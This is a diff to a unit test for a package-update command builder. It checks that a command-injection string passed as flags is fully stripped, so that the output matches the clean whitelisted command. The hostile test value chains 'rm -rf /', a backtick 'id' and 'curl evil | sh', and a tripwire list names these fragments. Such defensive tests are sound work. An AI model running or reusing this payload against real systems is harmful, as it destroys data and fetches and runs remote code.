@@ -37,10 +37,24 @@ def test_named_packages_with_flags():
 
 
 def test_unknown_flags_and_injection_are_dropped():
-    cmd = a.cmd_update_packages("", "nobest; rm -rf / --skip-broken `id` && curl evil | sh")
-    # Only the real, whitelisted flag survives ("nobest;" != "nobest", so it's dropped too);
-    # nothing hostile reaches the shell.
+    hostile = "nobest; rm -rf / --skip-broken `id` && curl evil | sh"
+    cmd = a.cmd_update_packages("", hostile)
+    # Only the real, whitelisted flag survives ("nobest;" != "nobest", so it's dropped too).
     assert '"$PKGMGR" upgrade -y --skip-broken' in cmd
     assert "--nobest" not in cmd
-    for bad in ("rm ", "`id`", "curl evil", "rf /", "nobest;"):
+
+    # THE REAL CHECK, and stronger than listing forbidden substrings: feeding
+    # the hostile string must produce EXACTLY the command that the one
+    # whitelisted flag produces on its own. Nothing from the attacker's input
+    # survived anywhere, whatever it happened to spell.
+    #
+    # This replaced a blanket `"rm " not in cmd`. That proxy broke the day the
+    # apt branch legitimately gained `rm -f` to clean up its own policy-rc.d
+    # guard -- a substring ban cannot tell the difference between the command
+    # containing `rm` and the ATTACKER putting it there. Comparing against the
+    # clean command can.
+    assert cmd == a.cmd_update_packages("", "skip-broken")
+
+    # Kept as a readable tripwire: fragments that could never be legitimate.
+    for bad in ("rm -rf", "`id`", "curl evil", "nobest;", "| sh"):
         assert bad not in cmd
